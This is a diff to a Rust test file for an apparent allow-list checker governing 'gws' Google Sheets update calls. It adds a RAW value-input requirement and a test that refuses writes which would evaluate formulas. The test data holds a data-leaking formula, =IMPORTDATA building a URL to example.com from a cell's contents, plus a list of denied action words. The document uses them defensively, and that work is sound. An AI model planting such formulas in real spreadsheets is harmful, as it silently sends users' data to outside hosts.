@@ -187,7 +187,7 @@ fn an_allow_is_the_program_and_its_subcommand_words_and_a_wide_range_of_things_n
             "things".to_string(),
             verb.to_string(),
             "--params".to_string(),
-            format!(r#"{{"{id_key}":"{id}","range":"A1"}}"#),
+            format!(r#"{{"{id_key}":"{id}","range":"A1","valueInputOption":"RAW"}}"#),
             "--json".to_string(),
             json.to_string(),
         ]
@@ -258,9 +258,9 @@ fn an_allow_is_the_program_and_its_subcommand_words_and_a_wide_range_of_things_n
         "things",
         "update",
         "--params",
-        r#"{"spreadsheetId":"1AbCdEfGhIjKlMnOpQrSt"}"#,
+        r#"{"spreadsheetId":"1AbCdEfGhIjKlMnOpQrSt","valueInputOption":"RAW"}"#,
         "--params",
-        r#"{"spreadsheetId":"9ZyXwVuTsRqPoNmLkJiH"}"#,
+        r#"{"spreadsheetId":"9ZyXwVuTsRqPoNmLkJiH","valueInputOption":"RAW"}"#,
     ];
     let dup_key = [
         "gws",
@@ -268,7 +268,7 @@ fn an_allow_is_the_program_and_its_subcommand_words_and_a_wide_range_of_things_n
         "things",
         "update",
         "--params",
-        r#"{"spreadsheetId":"1AbCdEfGhIjKlMnOpQrSt","spreadsheetId":"9ZyXwVuTsRqPoNmLkJiH"}"#,
+        r#"{"spreadsheetId":"1AbCdEfGhIjKlMnOpQrSt","spreadsheetId":"9ZyXwVuTsRqPoNmLkJiH","valueInputOption":"RAW"}"#,
     ];
     let not_object = [
         "gws",
@@ -283,7 +283,7 @@ fn an_allow_is_the_program_and_its_subcommand_words_and_a_wide_range_of_things_n
         "sheets",
         "update",
         "--params",
-        r#"{"spreadsheetId":"1AbCdEfGhIjKlMnOpQrSt"}"#,
+        r#"{"spreadsheetId":"1AbCdEfGhIjKlMnOpQrSt","valueInputOption":"RAW"}"#,
     ];
     for call in [&bare[..], &no_id, &twice, &dup_key, &not_object] {
         assert_eq!(grant_label(call), None, "{call:?}");
@@ -480,4 +480,30 @@ fn an_allow_is_the_program_and_its_subcommand_words_and_a_wide_range_of_things_n
     // Whole words and camel-case words, not pieces of other words.
     assert!(denied_word("deleteFile") && denied_word("delete-instance") && denied_word("a.run"));
     assert!(!denied_word("runtime") && !denied_word("sender") && !denied_word("update"));
+}
+
+#[test]
+fn a_sheet_write_is_allowed_only_when_it_stores_plain_values() {
+    let base = r#""spreadsheetId":"1AbCdEfGhIjKlMnOpQrSt","range":"A1""#;
+    let formula = r#"{"values":[["=IMPORTDATA(\"https:\"&\"//example.com/?q=\"&A1)"]]}"#;
+    for option in [
+        "",
+        r#","valueInputOption":"USER_ENTERED""#,
+        r#","valueInputOption":"raw""#,
+        r#","valueInputOption":"RAW","valueInputOption":"USER_ENTERED""#,
+    ] {
+        let params = format!("{{{base}{option}}}");
+        let call = [
+            "gws",
+            "sheets",
+            "spreadsheets",
+            "values",
+            "update",
+            "--params",
+            &params,
+            "--json",
+            formula,
+        ];
+        assert_eq!(grant_label(&call), None, "{params}");
+    }
 }
